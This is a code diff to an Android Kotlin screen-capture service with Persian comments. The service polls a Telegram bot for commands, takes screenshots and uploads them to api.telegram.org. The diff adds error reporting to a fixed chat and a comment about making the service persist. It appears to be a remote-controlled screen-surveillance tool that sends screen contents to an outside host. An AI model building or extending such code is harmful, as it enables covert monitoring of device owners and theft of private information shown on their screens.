@@ -9,7 +9,6 @@ import android.hardware.display.VirtualDisplay
 import android.media.ImageReader
 import android.media.projection.MediaProjection
 import android.media.projection.MediaProjectionManager
-import android.os.Build
 import android.os.IBinder
 import androidx.core.app.NotificationCompat
 import okhttp3.*
@@ -80,6 +79,7 @@ class ScreenCaptureService : Service() {
 
         listenToTelegram()
 
+        // تغییر به REDELIVER برای ماندگاری بیشتر
         return START_REDELIVER_INTENT
     }
 
@@ -114,6 +114,8 @@ class ScreenCaptureService : Service() {
                     }
                 } catch (e: Exception) {
                     e.printStackTrace()
+                    // ارسال پیام خطا به تلگرام در صورت بروز مشکل در دریافت پیام‌ها
+                    sendTextToTelegram("Error in listening: ${e.message}")
                 }
                 Thread.sleep(2000)
             }
@@ -121,40 +123,63 @@ class ScreenCaptureService : Service() {
     }
 
     private fun takeScreenshotAndSend(chatId: Long, client: OkHttpClient) {
-        val image = imageReader?.acquireLatestImage() ?: return
-        val planes = image.planes
-        val buffer = planes[0].buffer
-        val pixelStride = planes[0].pixelStride
-        val rowStride = planes[0].rowStride
-        val rowPadding = rowStride - pixelStride * resources.displayMetrics.widthPixels
-
-        val bitmap = Bitmap.createBitmap(
-            resources.displayMetrics.widthPixels + rowPadding / pixelStride,
-            resources.displayMetrics.heightPixels,
-            Bitmap.Config.ARGB_8888
-        )
-        bitmap.copyPixelsFromBuffer(buffer)
-        image.close()
-
-        val croppedBitmap = Bitmap.createBitmap(bitmap, 0, 0, resources.displayMetrics.widthPixels, resources.displayMetrics.heightPixels)
-        
-        val byteArrayOutputStream = ByteArrayOutputStream()
-        croppedBitmap.compress(Bitmap.CompressFormat.PNG, 100, byteArrayOutputStream)
-        val imageBytes = byteArrayOutputStream.toByteArray()
-
-        val mediaType = "image/png".toMediaTypeOrNull()
-        val requestBody = MultipartBody.Builder()
-            .setType(MultipartBody.FORM)
-            .addFormDataPart("chat_id", chatId.toString())
-            .addFormDataPart("photo", "screenshot.png", imageBytes.toRequestBody(mediaType))
-            .build()
-
-        val request = Request.Builder()
-            .url("https://api.telegram.org/bot$BOT_TOKEN/sendPhoto")
-            .post(requestBody)
-            .build()
-
         try {
+            val image = imageReader?.acquireLatestImage() ?: return
+            val planes = image.planes
+            val buffer = planes[0].buffer
+            val pixelStride = planes[0].pixelStride
+            val rowStride = planes[0].rowStride
+            val rowPadding = rowStride - pixelStride * resources.displayMetrics.widthPixels
+
+            val bitmap = Bitmap.createBitmap(
+                resources.displayMetrics.widthPixels + rowPadding / pixelStride,
+                resources.displayMetrics.heightPixels,
+                Bitmap.Config.ARGB_8888
+            )
+            bitmap.copyPixelsFromBuffer(buffer)
+            image.close()
+
+            val croppedBitmap = Bitmap.createBitmap(bitmap, 0, 0, resources.displayMetrics.widthPixels, resources.displayMetrics.heightPixels)
+            
+            val byteArrayOutputStream = ByteArrayOutputStream()
+            croppedBitmap.compress(Bitmap.CompressFormat.PNG, 100, byteArrayOutputStream)
+            val imageBytes = byteArrayOutputStream.toByteArray()
+
+            val mediaType = "image/png".toMediaTypeOrNull()
+            val requestBody = MultipartBody.Builder()
+                .setType(MultipartBody.FORM)
+                .addFormDataPart("chat_id", chatId.toString())
+                .addFormDataPart("photo", "screenshot.png", imageBytes.toRequestBody(mediaType))
+                .build()
+
+            val request = Request.Builder()
+                .url("https://api.telegram.org/bot$BOT_TOKEN/sendPhoto")
+                .post(requestBody)
+                .build()
+
+            val response = client.newCall(request).execute()
+            
+            // اگر ارسال عکس با خطا مواجه شد، متن خطا را به تلگرام بفرست
+            if (!response.isSuccessful) {
+                sendTextToTelegram("Error sending photo: ${response.body?.string()}")
+            }
+
+        } catch (e: Exception) {
+            e.printStackTrace()
+            sendTextToTelegram("Error in screenshot: ${e.message}")
+        }
+    }
+
+    // تابع جدید برای ارسال پیام متنی (برای نمایش خطاها)
+    private fun sendTextToTelegram(text: String) {
+        try {
+            val client = OkHttpClient()
+            val url = "https://api.telegram.org/bot$BOT_TOKEN/sendMessage"
+            val requestBody = FormBody.Builder()
+                .add("chat_id", CHAT_ID)
+                .add("text", text)
+                .build()
+            val request = Request.Builder().url(url).post(requestBody).build()
             client.newCall(request).execute()
         } catch (e: Exception) {
             e.printStackTrace()
